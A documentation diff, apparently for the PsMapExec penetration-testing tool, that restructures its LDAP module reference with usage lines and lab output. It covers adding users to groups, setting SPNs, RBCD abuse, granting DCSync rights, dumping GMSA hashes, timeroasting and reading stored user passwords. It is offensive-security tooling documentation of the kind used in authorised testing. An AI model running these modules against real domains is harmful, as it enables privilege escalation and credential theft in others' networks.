@@ -2033,61 +1986,330 @@ LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] 
 [*] Enabled Account CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL
 ```
 
-### ResetPassword
+## Group Management
 
-Resets the password of the account to a random value
+### AddToGroup
+
+Adds a specified object to a group
 
 ```powershell
-PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module ResetPassword -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -GroupDN [GroupDN] -TargetDN [TargetDN] -Module AddToGroup
 ```
 ```
-PS > PsMapExec ldap -Targets DC01 -Module ResetPassword -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+PS > PsMapExec ldap -Targets DC01 -Module AddToGroup -GroupDN "CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL" -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
 
 LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
 
-[*] Successfully reset "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL" password to qupaI4fV1Y3BHeXd
+[*] Successfully added CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL to CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL
 ```
 
-### AddComputer
+### RemoveFromGroup
 
-Adds a new computer account "Evil\_\*" to the domain with a random value password
+Removes a specified object from a group
 
 ```powershell
-PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module AddComputer
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -GroupDN [GroupDN] -TargetDN [TargetDN] -Module RemoveFromGroup
 ```
 ```
-PS > PsMapExec ldap -Targets DC01 -Module AddComputer
+PS > PsMapExec ldap -Targets DC01 -Module RemoveFromGroup -GroupDN "CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL" -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
 
 LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
 
-[*] Added Computer to security.local! 
-
-[*] Name     : Evil_fsBk 
-[*] Pass     : kfWG9Ro4TtJ216Um 
-[*] DN       : CN=Evil_fsBk,CN=Computers,DC=security,DC=local
+[*] Successfully removed CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL from CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL
 ```
 
-### RemoveComputer
+## SPN Management
 
-Removes the specified computer account from the domain
+### AddSPN
+
+Adds a new random SPN to the target account
 
 ```powershell
-PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module RemoveComputer
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -TargetDN [TargetDN] -Module AddSPN
 ```
 ```
-PS > PsMapExec ldap -Targets DC01 -Module RemoveComputer -TargetDN "CN=Evil_fsBk,CN=Computers,DC=security,DC=local"
+PS > PsMapExec ldap -Targets DC01 -Module AddSPN -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
 
 LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
 
-[*] Successfully removed "CN=Evil_fsBk,CN=Computers,DC=security,DC=local" from the domain.
+[*] Successfully set SPN "cifs/J30ZiozDkMQL4qbd.domain.com" for CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL
 ```
+
+### RemoveSPN
+
+Removes **ALL** SPNs from the target account
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -TargetDN [TargetDN] -Module RemoveSPN
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module RemoveSPN -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[*] Successfully Unset SPNs for CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL
+```
+
+## Delegation Management
+
+### AddRBCD
+
+Grant a trustee (-SID S-1-5-21-55... ) `ms-DS-Allowed-To-Act-On-Behalf-Of-Other-Identity` to the specified account
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -TargetDN [TargetDN] -SID [SID] -Module AddRBCD
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module AddRBCD -TargetDN "CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL" -SID "S-1-5-21-1201573619-2117991115-2379797238-1120"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[+] msDS-AllowedToActOnBehalfOfOtherIdentity successfully added on "CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL" for SID: S-1-5-21-1201573619-2117991115-2379797238-1120
+```
+
+### ConstrainedDelegation
+Enumerate user and computer objects configured for constrained delegation
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module ConstrainedDelegation
+```
+> Example Output
+```
+PS > PsMapExec LDAP -Targets winterfell -domain north.sevenkingdoms.local -module ConstrainedDelegation
+
+LDAP   192.168.56.11   WINTERFELL     NORTH.SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+
+[*] Users with Constrained Delegation
+
+Name                : jon.snow
+Enabled             : True
+AllowedToDelegateTo : CIFS/winterfell;CIFS/winterfell.north.sevenkingdoms.local
+
+[*] Computers with Constrained Delegation
+
+Name                : CASTELBLACK$
+FQDN                : castelblack.north.sevenkingdoms.local
+OperatingSystem     : Windows Server 2019 Datacenter Evaluation
+Enabled             : True
+AllowedToDelegateTo : HTTP/winterfell;HTTP/winterfell.north.sevenkingdoms.local
+```
+
+### RemoveRBCD
+
+Clears the `ms-DS-Allowed-To-Act-On-Behalf-Of-Other-Identity` attribute the for target.
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -TargetDN [TargetDN] -Module AddRBCD
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module RemoveRBCD -TargetDN "CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[+] msDS-AllowedToActOnBehalfOfOtherIdentity Removed from CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL
+```
+
+### UnconstrainedDelegation
+Enumerate user and computer objects configured for unconstrained delegation
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -module unconstrainedDelegation
+```
+> Example Output
+```
+PS > PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -module unconstrainedDelegation
+
+LDAP   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+
+[*] Unconstrained Delegation Users
+
+No users found with unconstrained delegation.
+
+[*] Unconstrained Delegation Computers
+
+Name          OperatingSystem                           Enabled IPAddress       DC
+----          ---------------                           ------- ---------       --
+KINGSLANDING$ Windows Server 2019 Datacenter Evaluation    True 192.168.56.10 True
+REDKEEP$      Windows Server 2019 Standard                 True 192.168.56.30 True
+```
+
+## Information Gathering
+
+### AdminCount
+
+Obtains each user and group with AdminCount=1 set.
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module AdminCount
+```
+> Example Output
+```
+PS C:\Users\moe\Desktop> PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -Module AdminCount
+
+LDAP   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+
+[*] AdminCount=1 Users
+
+admin_2
+Administrator
+cersei.lannister
+krbtgt
+Moe
+robert.baratheon
+vagrant
+
+[*] AdminCount=1 Groups
+Account Operators
+Administrators
+Backup Operators
+Domain Admins
+Domain Controllers
+DragonRider
+Enterprise Admins
+Enterprise Key Admins
+```
+
+### ComputerSIDs
+
+Obtains each computer SID in the domain
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module ComputerSIDs
+```
+> Example Output
+```
+PS C:\Users\moe\Desktop> PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -Module ComputerSIDs
+
+LDAP   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL         Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+
+[*] Computer SIDs
+
+sAMAccountName SID
+-------------- ---
+BVMDWWEQ$      S-1-5-21-4056014253-3096967110-678733760-1187
+CASTERLYROCK$  S-1-5-21-4056014253-3096967110-678733760-1126
+DRAGONSTONE$   S-1-5-21-4056014253-3096967110-678733760-1124
+Evil_127b$     S-1-5-21-4056014253-3096967110-678733760-1182
+Evil_bHx7$     S-1-5-21-4056014253-3096967110-678733760-1604
+```
+
+### MAQ
+
+Gets the domain Machine Account Quota value.
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module MAQ
+```
+```
+PS > PsMapExec ldap -Targets DC01.Security.local -Module maq
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+Machine Account Quota: 10
+```
+
+### UserDescriptions
+
+Obtains each user that has a description.
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module UserDescriptions
+```
+> Example Output
+```
+PS > PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -u rc4 -p Password123 -Module UserDescriptions
+
+LDAP   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+
+[*] Users with Description
+
+sAMAccountName    Description
+--------------    -----------
+Administrator     Built-in account for administering the computer/domain
+cersei.lannister  Cersei Lanister
+Guest             Built-in account for guest access to the computer/domain
+jaime.lannister   Jaime Lanister
+joffrey.baratheon Joffrey Baratheon
+krbtgt            Key Distribution Center Service Account
+lord.varys        Lord Varys
+lysa.arryn        Lysa Arryn
+maester.pycelle   Maester Pycelle
+```
+
+### UserLogonRestrictions
+
+Obtains each user that has logon restrictions applied
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module UserLogonRestrictions
+```
+> Example Output
+```
+PS > PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -Module UserLogonRestrictions
+
+LDAP   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+
+[*] Users Logon Restrictions
+
+sAMAccountName AllowedToLogon
+-------------- --------------
+admin_1        the-eyrie
+```
+
+### UserPasswords
+
+Obtains each user that has the ```userPassword``` or ```unixUserPassword``` attribute populated.
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module UserPasswords
+```
+> Example Output
+```
+PS > PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -u rc4 -p Password123 -Module UserPasswords
+
+LDAP   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL         Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+
+[*] Users SIDs
+
+sAMAccountName userPassword unixPassword
+-------------- ------------ ------------
+admin_1        Password123     Un1xPass!
+```
+
+### UserSIDs
+
+Obtains each user SID in the domain
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module UserSIDs
+```
+> Example Output
+```
+PS C:\Users\moe\Desktop> PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -Module UserSIDs
+
+LDAP   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+
+[*] Users SIDs
+
+sAMAccountName       SID
+--------------       ---
+$V31000-ECFT78ITR5GR S-1-5-21-4056014253-3096967110-678733760-1151
+admin_1              S-1-5-21-4056014253-3096967110-678733760-1173
+admin_2              S-1-5-21-4056014253-3096967110-678733760-1181
+Administrator        S-1-5-21-4056014253-3096967110-678733760-500
+cersei.lannister     S-1-5-21-4056014253-3096967110-678733760-1115
+ESSOS$               S-1-5-21-4056014253-3096967110-678733760-1105
+Guest                S-1-5-21-4056014253-3096967110-678733760-501
+```
+
+## Privilege Escalation
 
 ### Elevate
 
 Elevates the specified account to perform DCSync within the targeted DC's domain.
 
 ```powershell
-PsMapExec ldap -Targets DC01 -Module Elevate -TargetDN "CN=Mendez,CN=Users,DC=SECURITY,DC=LOCAL"
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -TargetDN [TargetDN] -Module Elevate
 ```
 ```
 PS > PsMapExec ldap -Targets DC01 -Module Elevate -TargetDN "CN=Mendez,CN=Users,DC=SECURITY,DC=LOCAL"
@@ -2103,34 +2325,28 @@ LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] 
 [+] Successfully granted DCSync rights to CN=Mendez,CN=Users,DC=SECURITY,DC=LOCAL
 ```
 
-### AddRBCD
+## Credential Extraction
 
-Grant a trustee (-SID S-1-5-21-55... ) `ms-DS-Allowed-To-Act-On-Behalf-Of-Other-Identity` to the specified account
-
-```powershell
-PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module AddRBCD -TargetDN "CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL" -SID "S-1-5-21-557848230-2785663121-4227600060-1105"
-```
-```
-PS > PsMapExec ldap -Targets DC01 -Module AddRBCD -TargetDN "CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL" -SID "S-1-5-21-1201573619-2117991115-2379797238-1120"
-
-LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
-
-[+] msDS-AllowedToActOnBehalfOfOtherIdentity successfully added on "CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL" for SID: S-1-5-21-1201573619-2117991115-2379797238-1120
-```
-
-### RemoveRBCD
-
-Clears the `ms-DS-Allowed-To-Act-On-Behalf-Of-Other-Identity` attribute the for target.
+### GMSA
+Dumps GMSA credentials
 
 ```powershell
-PsMapExec ldap -Targets DC01 -Module AddRBCD -TargetDN "CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL"
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module GMSA
 ```
 ```
-PS > PsMapExec ldap -Targets DC01 -Module RemoveRBCD -TargetDN "CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL"
+PS > PsMapExec ldap -Targets MEEREEN -Username "BRAAVOS$" -Hash 216510998B7C442ED7A48362F067959F -Module GMSA
 
-LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+LDAP   192.168.56.12   MEEREEN   ESSOS.LOCAL   Windows Server 2016 Standard Evaluation     [+] SUCCESS
 
-[+] msDS-AllowedToActOnBehalfOfOtherIdentity Removed from CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL
+Authenticated to MEEREEN.ESSOS.LOCAL as ESSOS\BRAAVOS$
+
+GMSA Account         : ESSOS.LOCAL\gmsaDragon$
+Password valid until : 10/09/2025 14:54:59
+
+rc4_hmac             : 85b952359bee0656b74f4259810f7cad
+aes128_cts_hmac_sha1 : c985f4f4d9c2b033bbff1feb25b5aa22
+aes256_cts_hmac_sha1 : 25430549f280401c239c175588c1f8e9b0cbd44e9496e4e0c54b9d03d18c5aca
+des_cbc_md5          : efa47ab31ae0d92f
 ```
 
 ### TimeRoast
@@ -2138,7 +2354,7 @@ LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] 
 Performs authenticated timeroasting. Output for this module will be written to `$pwd\PME\TimeRoast`
 
 ```powershell
-PsMapExec ldap -Targets DC01 -Module timeroast -ShowOutput
+PsMapExec LDAP -Targets [Target] -Domain [Domain] -Module timeroast -ShowOutput
 ```
 > Example Output
 ```
@@ -2146,16 +2362,29 @@ PS > PsMapExec ldap -Targets DC01 -Module timeroast -ShowOutput
 
 LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
 
-DC01:$sntp-ms$85ea8c46717179c44e2d4358d9fafef1$1c0111e900000000000a153a4c4f434cebd8870402c1cd95e1b8428bffbfcd0aebd8a3013eea6a6cebd8a3013eeade2f
-WS01:$sntp-ms$f87f9cb07b5979b50193fa4614263103$1c0111e900000000000a153a4c4f434cebd8870402fce746e1b8428bffbfcd0aebd8a3013f25bed6ebd8a3013f25ec22
-SECURITY-CA:$sntp-ms$75feee7f3fddb4a038737993000675f6$1c0111e900000000000a153a4c4f434cebd887040333764fe1b8428bffbfcd0aebd8a3013f5c4a83ebd8a3013f5c797d
-WS-APPLOCKER:$sntp-ms$337efdb73a5e4f938d2a26302d8085de$1c0111e900000000000a153a4c4f434cebd88704036526cbe1b8428bffbfcd0aebd8a3013f8dfe5aebd8a3013f8e2ba7
-SRV2012:$sntp-ms$d8cd7853133544cfec03ffc87be5df98$1c0111e900000000000a153a4c4f434cebd88704012b5441e1b8428bffbfcd0aebd8a301412b3b17ebd8a301412b6000
-MSSQL02:$sntp-ms$f696285150163570002d73046de06ebe$1c0111e900000000000a153a4c4f434cebd88704015f6fd2e1b8428bffbfcd0aebd8a301415f56a7ebd8a301415f7d3e
-WS07:$sntp-ms$4fd4bc375929f5f628b1f09a61ca380d$1c0111e900000000000a153a4c4f434cebd88704018c3603e1b8428bffbfcd0aebd8a301418c1b2bebd8a301418c451d
-MSSQL01:$sntp-ms$6722e0c81bc51cb901191b9222a35b75$1c0111e900000000000a153a4c4f434cebd8870401b634dae1b8428bffbfcd0aebd8a30141b61f0bebd8a30141b63eeb
-VULNCOMPUTER:$sntp-ms$b084c140db37a1685235eebe97cb6c1f$1c0111e900000000000a153a4c4f434cebd8870401106d35e1b8428bffbfcd0aebd8a3014528e77febd8a30145290c68
-Evil_yJbI:$sntp-ms$91537a27a87b1cd7280ba9ff460c272f$1c0111e900000000000a153a4c4f434cebd887040119c751e1b8428bffbfcd0aebd8a3014532419bebd8a30145326684
+DC01:$sntp-ms$85ea8c46717179c44e2d4358d9fafef1$1c0111e900000000000a153a4c4f434cebd887...
+WS01:$sntp-ms$f87f9cb07b5979b50193fa4614263103$1c0111e900000000000a153a4c4f434cebd887...
+SECURITY-CA:$sntp-ms$75feee7f3fddb4a038737993000675f6$1c0111e900000000000a153a4c4f434...
+WS-APPLOCKER:$sntp-ms$337efdb73a5e4f938d2a26302d8085de$1c0111e900000000000a153a4c4f43...
+SRV2012:$sntp-ms$d8cd7853133544cfec03ffc87be5df98$1c0111e900000000000a153a4c4f434cebd...
+```
+
+## Authentication & Validation
+
+### whoami
+
+Validates the authenticating user to the LDAP server.
+
+```powershell
+PsMapExec LDAP -Targets [Target] -Domain [Domain] -Module whoami
+```
+> Example Output
+```
+PS > PsMapExec LDAP -Targets all -Domain essos.local -Username khal.drogo -Password horse -Module whoami
+
+LDAP   192.168.56.12   MEEREEN   ESSOS.LOCAL   Windows Server 2016 Standard Evaluation     [+] SUCCESS
+
+ Authenticated as ESSOS\khal.drogo
 ```
 
 &nbsp;
